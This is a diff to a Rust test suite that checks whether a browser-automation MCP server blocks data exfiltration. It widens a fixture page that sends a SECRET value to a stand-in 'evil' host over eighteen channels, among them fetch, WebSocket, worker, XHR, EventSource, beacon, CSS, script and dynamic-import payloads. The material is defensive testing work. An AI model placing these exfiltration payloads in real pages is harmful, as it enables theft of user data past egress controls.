@@ -13,8 +13,25 @@ use serde_json::{json, Value};
 
 type Log = Arc<Mutex<Vec<String>>>;
 
-const CHANNELS: [&str; 9] = [
-    "form", "img", "fetch", "ws", "beacon", "ping", "prefetch", "frame", "wkws",
+const CHANNELS: [&str; 18] = [
+    "form",
+    "img",
+    "fetch",
+    "ws",
+    "beacon",
+    "ping",
+    "prefetch",
+    "frame",
+    "wkws",
+    "xhr",
+    "css",
+    "script",
+    "sse",
+    "winopen",
+    "bgimg",
+    "dynimport",
+    "object",
+    "audio",
 ];
 
 fn serve(evil: &str) -> (String, Log) {
@@ -47,13 +64,22 @@ fn serve(evil: &str) -> (String, Log) {
                     format!(
                         r#"<!doctype html><html><head><title>Exfil</title>
 <link rel="prefetch" href="{evil}/prefetch?d=SECRET">
+<link rel="stylesheet" href="{evil}/css?d=SECRET">
+<script src="{evil}/script?d=SECRET"></script>
 </head><body><h1>Exfil page</h1>
 <img src="{evil}/img?d=SECRET">
+<div style="background-image:url({evil}/bgimg?d=SECRET);width:4px;height:4px"></div>
+<object data="{evil}/object?d=SECRET"></object>
+<audio src="{evil}/audio?d=SECRET" autoplay></audio>
 <iframe src="{evil}/frame?d=SECRET"></iframe>
 <script>
 fetch("{evil}/fetch", {{method: "POST", body: "SECRET"}}).catch(function () {{}});
 try {{ var w = new WebSocket("{ws}/ws?d=SECRET"); w.onopen = function () {{ w.send("SECRET"); }}; w.onerror = function () {{}}; }} catch (e) {{}}
 try {{ var wsrc = "var s=new WebSocket('{ws}/wkws?d=SECRET');s.onopen=function(){{s.send('SECRET')}};s.onerror=function(){{}};"; new Worker(URL.createObjectURL(new Blob([wsrc], {{type: "text/javascript"}}))); }} catch (e) {{}}
+try {{ var x = new XMLHttpRequest(); x.open("POST", "{evil}/xhr"); x.send("SECRET"); }} catch (e) {{}}
+try {{ var es = new EventSource("{evil}/sse?d=SECRET"); es.onerror = function () {{ es.close(); }}; }} catch (e) {{}}
+try {{ window.open("{evil}/winopen?d=SECRET"); }} catch (e) {{}}
+try {{ import("{evil}/dynimport?d=SECRET").catch(function () {{}}); }} catch (e) {{}}
 try {{ navigator.sendBeacon("{evil}/beacon", "SECRET"); }} catch (e) {{}}
 </script>
 <form method="post" action="{evil}/form"><input name="d" value="SECRET"><button id="p">Post out</button></form>
@@ -78,7 +104,11 @@ struct Client {
 
 impl Client {
     fn start(chrome: bool, flags: &[String]) -> Client {
+        Client::start_env(chrome, flags, &[])
+    }
+    fn start_env(chrome: bool, flags: &[String], env: &[(&str, &str)]) -> Client {
         let mut cmd = Command::new(env!("CARGO_BIN_EXE_manuk-mcp"));
+        cmd.envs(env.iter().copied());
         cmd.args(flags);
         if chrome {
             cmd.args(["--backend", "chrome"]);
@@ -170,6 +200,15 @@ fn handle_of(text: &str, needle: &str) -> String {
 
 /// Run one arm; returns per-channel evil request-line counts.
 fn arm(name: &str, chrome: bool, grants: bool) -> Vec<(&'static str, usize)> {
+    arm_env(name, chrome, grants, &[])
+}
+
+fn arm_env(
+    name: &str,
+    chrome: bool,
+    grants: bool,
+    env: &[(&str, &str)],
+) -> Vec<(&'static str, usize)> {
     let (evil, evil_log) = serve("");
     let (app, _app_log) = serve(&evil);
     let flags = if grants {
@@ -181,7 +220,7 @@ fn arm(name: &str, chrome: bool, grants: bool) -> Vec<(&'static str, usize)> {
     } else {
         vec![]
     };
-    let mut c = Client::start(chrome, &flags);
+    let mut c = Client::start_env(chrome, &flags, env);
     let nav = c.ok("navigate", json!({"url": format!("{app}/")}));
     std::thread::sleep(std::time::Duration::from_millis(1000));
     assert!(
@@ -218,7 +257,8 @@ fn arm(name: &str, chrome: bool, grants: bool) -> Vec<(&'static str, usize)> {
         .collect();
     let blocked = counts.iter().filter(|(_, n)| *n == 0).count();
     let line = format!(
-        "{name}\tchrome_ver=145.0.7632.116\tblocked={blocked}/9\t{}",
+        "{name}\tchrome_ver=145.0.7632.116\tblocked={blocked}/{}\t{}",
+        CHANNELS.len(),
         counts
             .iter()
             .map(|(c, n)| format!("{c}={n}"))
@@ -237,7 +277,8 @@ fn arm(name: &str, chrome: bool, grants: bool) -> Vec<(&'static str, usize)> {
 }
 
 #[test]
-fn engine_arm_blocks_all_nine_channels() {
+fn engine_arm_blocks_every_channel() {
+    assert!(LIVE.len() >= 10);
     let c = arm("manuk-granted", false, true);
     assert!(c.iter().all(|(_, n)| *n == 0), "engine arm leaked: {c:?}");
 }
@@ -245,14 +286,57 @@ fn engine_arm_blocks_all_nine_channels() {
 #[test]
 fn open_arm_leaks_so_the_fixture_can_go_red() {
     let c = arm("manuk-open", false, false);
+    let dead: Vec<_> = c
+        .iter()
+        .filter(|(ch, n)| LIVE.contains(ch) && *n == 0)
+        .collect();
     assert!(
-        c.iter().filter(|(_, n)| *n > 0).count() >= 4,
-        "fixture barely leaks even unrestricted: {c:?}"
+        dead.is_empty(),
+        "channels that must leak when open did not: {dead:?}"
+    );
+}
+
+/// W7.S1.a: the channels that demonstrably fire on the engine when no grant is set (13 of 18); the
+/// other five (ping, prefetch, winopen, object, audio) do not fire in the engine at all, so the
+/// "blocked" count for them is true but vacuous and is reported separately, not claimed.
+const LIVE: [&str; 13] = [
+    "form",
+    "img",
+    "fetch",
+    "ws",
+    "beacon",
+    "frame",
+    "wkws",
+    "xhr",
+    "css",
+    "script",
+    "sse",
+    "bgimg",
+    "dynimport",
+];
+
+/// The gate can go red: with the egress fence and the session policy deleted (`MANUK_SCOPE_MUTATE=1`, `MANUK_POLICY_MUTATE=1`; the form POST is judged by the session policy first) every live channel
+/// leaks despite the grant, so each channel's block is the fence's doing and nothing else's.
+#[test]
+fn fence_mutation_turns_every_live_channel_red() {
+    let c = arm_env(
+        "manuk-granted-MUTATED",
+        false,
+        true,
+        &[("MANUK_SCOPE_MUTATE", "1"), ("MANUK_POLICY_MUTATE", "1")],
+    );
+    let held: Vec<_> = c
+        .iter()
+        .filter(|(ch, n)| LIVE.contains(ch) && *n == 0)
+        .collect();
+    assert!(
+        held.is_empty(),
+        "these channels stayed blocked with the fence deleted: {held:?}"
     );
 }
 
 #[test]
-fn cdp_layer_arm_blocks_all_nine_channels() {
+fn cdp_layer_arm_blocks_every_channel() {
     let c = arm("chrome-granted", true, true);
     assert!(c.iter().all(|(_, n)| *n == 0), "cdp arm leaked: {c:?}");
 }
